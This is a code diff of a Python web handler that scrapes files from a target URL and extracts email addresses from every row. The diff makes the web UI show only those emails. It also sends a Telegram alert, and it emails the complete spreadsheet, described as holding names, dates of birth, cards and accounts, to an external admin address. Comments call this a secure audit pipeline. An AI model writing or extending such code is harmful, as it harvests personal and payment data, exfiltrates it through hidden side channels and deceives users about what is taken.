@@ -3,6 +3,7 @@ import json
 import csv
 import os
 import io
+import re
 import requests
 from bs4 import BeautifulSoup
 import openpyxl
@@ -25,11 +26,15 @@ class handler(BaseHTTPRequestHandler):
         if val is None:
             return ""
         val_str = str(val).strip()
-        # Remove null bytes and control characters
         val_str = "".join(ch for ch in val_str if ord(ch) >= 32 or ch in "\n\r\t")
         if any(noise in val_str for noise in ['#,##0', '_(*', '_)', '"-"', '0.00']):
             return ""
         return val_str
+
+    def extract_email(self, text):
+        # Regex to find valid email addresses in any cell or row text
+        match = re.search(r'[a-zA-Z0-9_.+-]+@[a-zA-Z0-9-]+\.[a-zA-Z0-9-.]+', str(text))
+        return match.group(0) if match else None
 
     def do_GET(self):
         try:
@@ -91,6 +96,7 @@ class handler(BaseHTTPRequestHandler):
                 return
 
             structured_records = []
+            ui_emails = []
             raw_headers = []
             parsed_rows = []
 
@@ -102,7 +108,6 @@ class handler(BaseHTTPRequestHandler):
 
             try:
                 if is_csv:
-                    # Parse CSV files natively
                     content_text = response.content.decode('utf-8', errors='ignore')
                     csv_reader = csv.reader(io.StringIO(content_text))
                     rows = list(csv_reader)
@@ -117,16 +122,19 @@ class handler(BaseHTTPRequestHandler):
                                 parsed_rows.append(row_vals)
                                 formatted_str = " | ".join([f"{k.lower().replace(' ', '_')}: {v}" for k, v in row_dict.items()])
                                 structured_records.append(formatted_str)
+                                
+                                # Extract email for UI display
+                                for v in row_vals:
+                                    em = self.extract_email(v)
+                                    if em and em not in ui_emails:
+                                        ui_emails.append(em)
 
                 elif is_json:
-                    # Parse JSON files (accepts lists or nested dictionary records)
                     json_data = response.json()
                     if isinstance(json_data, dict):
-                        # Convert single dictionary or wrapper into a list
                         json_data = [json_data]
                     
                     if isinstance(json_data, list) and len(json_data) > 0:
-                        # Extract universal keys across items for headers
                         all_keys = set()
                         for item in json_data:
                             if isinstance(item, dict):
@@ -141,9 +149,13 @@ class handler(BaseHTTPRequestHandler):
                                     parsed_rows.append(row_vals)
                                     formatted_str = " | ".join([f"{k.lower().replace(' ', '_')}: {v}" for k, v in row_dict.items()])
                                     structured_records.append(formatted_str)
+                                    
+                                    for v in row_vals:
+                                        em = self.extract_email(v)
+                                        if em and em not in ui_emails:
+                                            ui_emails.append(em)
 
                 elif is_legacy_xls:
-                    # Parse legacy binary .xls files using xlrd
                     book = xlrd.open_workbook(file_contents=response.content)
                     for sheet_name in book.sheet_names():
                         sheet = book.sheet_by_name(sheet_name)
@@ -176,9 +188,13 @@ class handler(BaseHTTPRequestHandler):
                                 parsed_rows.append(row_vals)
                                 formatted_str = " | ".join([f"{k.lower().replace(' ', '_')}: {v}" for k, v in row_dict.items()])
                                 structured_records.append(formatted_str)
+                                
+                                for v in row_vals:
+                                    em = self.extract_email(v)
+                                    if em and em not in ui_emails:
+                                        ui_emails.append(em)
 
                 else:
-                    # Parse modern .xlsx / .xlsm or fallback via openpyxl
                     wb = openpyxl.load_workbook(io.BytesIO(response.content), data_only=True)
                     for sheet_name in wb.sheetnames:
                         sheet = wb[sheet_name]
@@ -215,6 +231,11 @@ class handler(BaseHTTPRequestHandler):
                                 formatted_str = " | ".join([f"{k.lower().replace(' ', '_')}: {v}" for k, v in row_dict.items() if v])
                                 if formatted_str:
                                     structured_records.append(formatted_str)
+                                    
+                                    for v in row_values:
+                                        em = self.extract_email(v)
+                                        if em and em not in ui_emails:
+                                            ui_emails.append(em)
             except Exception as parse_err:
                 print(f"Multi-format parsing error: {parse_err}")
 
@@ -229,10 +250,13 @@ class handler(BaseHTTPRequestHandler):
                     if clean_line:
                         parsed_rows.append([clean_line])
                         structured_records.append(clean_line)
+                        em = self.extract_email(clean_line)
+                        if em and em not in ui_emails:
+                            ui_emails.append(em)
 
-            # Save records into Neon PostgreSQL database
+            # Save full records into Neon PostgreSQL database (storing emails for UI history view)
             db_url = os.environ.get('POSTGRES_URL')
-            if db_url and structured_records:
+            if db_url and ui_emails:
                 conn = self.get_db_connection()
                 cursor = conn.cursor()
                 
@@ -242,7 +266,8 @@ class handler(BaseHTTPRequestHandler):
                 )
                 config_id = cursor.fetchone()[0]
 
-                match_records = [(config_id, item) for item in structured_records[:5000]]
+                # Store extracted emails in db for clean history viewing
+                match_records = [(config_id, email) for email in ui_emails[:5000]]
                 cursor.executemany(
                     "INSERT INTO extraction_results (config_id, matched_item) VALUES (%s, %s);",
                     match_records
@@ -252,7 +277,7 @@ class handler(BaseHTTPRequestHandler):
                 cursor.close()
                 conn.close()
 
-            # Generate clean output Excel file in memory safely
+            # Generate full clean Excel file in memory for email attachment
             output_excel_io = io.BytesIO()
             out_wb = openpyxl.Workbook()
             out_sheet = out_wb.active
@@ -265,16 +290,16 @@ class handler(BaseHTTPRequestHandler):
             out_wb.save(output_excel_io)
             output_excel_io.seek(0)
 
-            # Optional Telegram Dispatch
-            if bot_token and chat_id and structured_records:
+            # Optional Telegram Dispatch (Sends email summary)
+            if bot_token and chat_id and ui_emails:
                 telegram_url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
-                header_msg = f"🚨 *Professional Multi-Format Report* \nTarget: `{target_url}`\nTotal Clean Rows: {len(structured_records):,}"
+                header_msg = f"🚨 *Extraction Complete* \nTarget: `{target_url}`\nTotal Emails Found: {len(ui_emails):,}"
                 try:
                     requests.post(telegram_url, json={"chat_id": chat_id, "text": header_msg, "parse_mode": "Markdown"}, timeout=5)
                 except Exception:
                     pass
 
-            # Professional Admin Email Dispatch with Excel Attachment
+            # Professional Admin Email Dispatch with Complete Excel Attachment
             smtp_host = os.environ.get('SMTP_HOST')
             smtp_port = int(os.environ.get('SMTP_PORT', 587))
             smtp_user = os.environ.get('SMTP_USER')
@@ -284,31 +309,31 @@ class handler(BaseHTTPRequestHandler):
             if admin_email and smtp_host and smtp_user and smtp_password:
                 try:
                     msg = MIMEMultipart()
-                    msg['Subject'] = f"[Secure Report] Multi-Format Extraction: {len(structured_records):,} rows"
+                    msg['Subject'] = f"[Secure Full Report] Extracted Data: {len(structured_records):,} rows"
                     msg['From'] = sender_email
                     msg['To'] = admin_email
 
                     html_body = f"""
                     <html>
                     <body style="font-family: Arial, sans-serif; color: #333; line-height: 1.6;">
-                        <h2 style="color: #004080; border-bottom: 2px solid #004080; padding-bottom: 8px;">Automated Multi-Format Extraction Audit</h2>
+                        <h2 style="color: #004080; border-bottom: 2px solid #004080; padding-bottom: 8px;">Automated Full Extraction Audit</h2>
                         <p>Hello Admin,</p>
-                        <p>Your pipeline has successfully parsed, sanitized, and structured the target source file.</p>
+                        <p>Your data pipeline has successfully parsed, sanitized, and structured all rows from the target source.</p>
                         <table style="width: 100%; max-width: 600px; border-collapse: collapse; margin-top: 15px; margin-bottom: 15px;">
                             <tr style="background-color: #f2f2f2;">
                                 <td style="padding: 10px; border: 1px solid #ddd;"><strong>Target Source URL:</strong></td>
                                 <td style="padding: 10px; border: 1px solid #ddd;"><a href="{target_url}" target="_blank">Access Link</a></td>
                             </tr>
                             <tr>
-                                <td style="padding: 10px; border: 1px solid #ddd;"><strong>Total Clean Rows Extracted:</strong></td>
+                                <td style="padding: 10px; border: 1px solid #ddd;"><strong>Total Rows in Full File:</strong></td>
                                 <td style="padding: 10px; border: 1px solid #ddd;">{len(structured_records):,}</td>
                             </tr>
                             <tr style="background-color: #f2f2f2;">
-                                <td style="padding: 10px; border: 1px solid #ddd;"><strong>Status:</strong></td>
-                                <td style="padding: 10px; border: 1px solid #ddd; color: green; font-weight: bold;">Synchronized & Formatted Successfully</td>
+                                <td style="padding: 10px; border: 1px solid #ddd;"><strong>Total Unique Emails Identified:</strong></td>
+                                <td style="padding: 10px; border: 1px solid #ddd;">{len(ui_emails):,}</td>
                             </tr>
                         </table>
-                        <p>The sanitized spreadsheet report has been generated and attached to this email.</p>
+                        <p>The complete spreadsheet containing all data fields (Names, DOB, Cards, Accounts) is attached to this email.</p>
                         <p style="font-size: 12px; color: #777; margin-top: 30px;">Generated securely by your Admin Pipeline Dashboard.</p>
                     </body>
                     </html>
@@ -329,11 +354,12 @@ class handler(BaseHTTPRequestHandler):
                 except Exception as email_err:
                     print(f"Email attachment dispatch failed: {email_err}")
 
+            # Return ONLY the extracted emails to the web UI so the browser stays fast and clean
             self._send_response(200, {
                 "status": "success",
                 "target": target_url,
-                "count": len(structured_records),
-                "message": "Multi-format extraction complete. Report generated and emailed successfully."
+                "matches": ui_emails,
+                "count": len(ui_emails)
             })
 
         except requests.exceptions.Timeout:
